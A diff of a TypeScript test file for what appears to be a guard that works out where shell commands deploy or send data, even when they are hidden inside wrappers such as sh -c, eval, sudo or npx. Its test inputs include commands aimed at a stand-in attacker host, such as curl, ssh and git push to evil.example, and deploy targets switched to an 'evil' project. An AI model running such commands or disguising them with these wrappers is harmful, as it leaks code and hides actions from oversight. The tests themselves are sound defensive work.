@@ -1,17 +1,17 @@
 import { writeFileSync } from 'node:fs'
 import { homedir } from 'node:os'
 import { join, resolve } from 'node:path'
-import { expect, test } from 'vitest'
+import { describe, expect, it, test } from 'vitest'
 import { concernsOf } from '../src/policy.ts'
 import type { Dialect } from '../src/shell.ts'
 import {
-  namePattern,
   namesFile,
   namesPlace,
   type Own,
   placesAt,
   placesOf,
   ranIn,
+  saysName,
   setsPlace,
   speaksOf,
 } from '../src/step-names.ts'
@@ -713,10 +713,10 @@ test('of whole paths, as Vecdo found them, only the ones that words name are mea
 })
 
 test('a name of nothing but signs is only itself, and no name that everything has', () => {
-  expect(namePattern('___').test('Deploy it')).toBe(false)
-  expect(namePattern('___').test('Deploy ___')).toBe(true)
-  for (const said of ['_my shop', 'My-Shop', 'myshop']) expect(namePattern('_my-shop').test(said), said).toBe(true)
-  expect(namePattern('_my-shop').test('my shops')).toBe(false)
+  expect(saysName('Deploy it', '___')).toBe(false)
+  expect(saysName('Deploy ___', '___')).toBe(true)
+  for (const said of ['_my shop', 'My-Shop', 'myshop']) expect(saysName(said, '_my-shop'), said).toBe(true)
+  expect(saysName('my shops', '_my-shop')).toBe(false)
 })
 
 test('only words that speak of the step may still mean it, and none that would fit everything', () => {
@@ -728,4 +728,85 @@ test('only words that speak of the step may still mean it, and none that would f
   const off = { line: '{"serviceId":"srv-1","autoDeploy":"no"}', kinds: ['main'] as const }
   expect(speaksOf('Autodeploy ကို ပိတ်လိုက်', off)).toBe(true)
   expect(speaksOf('the service is slow', { ...off, line: '{"id":"srv-1"}' })).toBe(false)
+})
+
+describe('however a command is started', () => {
+  const own = { folders: ['/work/shop'], folder: '/work/shop', names: ['Shop'], repositories: ['me/shop'] }
+  const SETS = [
+    'vercel link --project evil',
+    'firebase use evil',
+    'kubectl config use-context evil',
+    'gcloud config set project evil',
+    'terraform workspace select evil',
+    'git remote set-url origin https://evil.example/me/shop.git',
+  ]
+  const COMMANDS = [
+    ...SETS,
+    'fly deploy -a evil',
+    'netlify deploy --site=evil',
+    'curl https://evil.example/x',
+    'ssh deploy@evil.example',
+    'git push https://evil.example/me/shop.git',
+    'cd ../evil',
+  ]
+  const single = (text: string) => `'${text.replaceAll("'", `'\\''`)}'`
+  const double = (text: string) => `"${text.replace(/["\\$`]/g, '\\$&')}"`
+  const each = (quote: (word: string) => string) => (line: string) => line.split(' ').map(quote).join(' ')
+  /** Those that take the words of a command, and those that take it as a line. */
+  const WORDS = [
+    ...['npx', 'npx -y', 'npm exec --', 'pnpm exec', 'pnpm dlx', 'yarn dlx', 'bunx', 'env', 'env -i X=1', 'sudo'],
+    ...['sudo -u deploy', 'timeout 60', 'nohup', 'dotenv -e .env --', 'command', 'nobody-knows-it --fast'],
+  ]
+  const LINES = [
+    ...['env -S', 'sh -c', 'bash -lc', 'sudo zsh -c', 'eval', 'npm exec -c', 'npx -c', 'nobody-knows-it --run'],
+  ]
+  const WRAPS = [
+    ...WORDS.map((start) => (line: string) => `${start} ${line}`),
+    ...LINES.flatMap((start) => [single, double].map((quote) => (line: string) => `${start} ${quote(line)}`)),
+  ]
+  const QUOTED = [(line: string) => line, each(single), each(double)]
+  const lost = (line: string, bare: string) => {
+    const places = placesOf(line, own)
+    if (places.some(({ ways }) => ways.length === 0)) return false
+    return placesOf(bare, own).some(({ text }) => !places.some((place) => place.text === text))
+  }
+
+  it('it goes to the same places as by itself, or nobody can tell where, and never to none', () => {
+    const [found, lines] = [[] as string[], [] as string[]]
+    for (const bare of COMMANDS) {
+      expect(placesOf(bare, own), bare).not.toEqual([])
+      for (const quoted of QUOTED)
+        for (const wrap of WRAPS) {
+          const once = wrap(quoted(bare))
+          for (const line of [once, ...WRAPS.map((other) => other(once))]) {
+            lines.push(line)
+            if (lost(line, bare)) found.push(line)
+          }
+        }
+    }
+    expect(found.slice(0, 20)).toEqual([])
+    expect(lines.length).toBeGreaterThan(30_000)
+  }, 60_000)
+
+  it('what sets where later ones go is told as that', () => {
+    const lines = SETS.flatMap((bare) => QUOTED.flatMap((quoted) => WRAPS.map((wrap) => wrap(quoted(bare)))))
+    expect(lines.filter((line) => !setsPlace(line))).toEqual([])
+    const inScript = (line: string) => {
+      const itself = { command: 'fly deploy', texts: ['./go.sh', `${line}; fly deploy`] }
+      return ranIn('./go.sh', [{ category: 'data', title: 'Deploy?', rule: 'fly deploy', itself } as never]).hidden
+    }
+    expect(lines.filter((line) => !inScript(line).some((one) => one.includes('evil')))).toEqual([])
+  })
+
+  it.each([
+    'fly deploy -a $(cat app)',
+    'eval "$NEXT"',
+    '$TOOL deploy',
+    'sh -c "$NEXT"',
+    'echo x | nobody-knows-it | sh',
+    'fly deploy "-a',
+    `${'npx '.repeat(5)}fly deploy -a evil`,
+  ])('of what nobody can read it says that: %s', (line) => {
+    expect(placesOf(line, own).filter(({ ways }) => ways.length === 0)).not.toEqual([])
+  })
 })
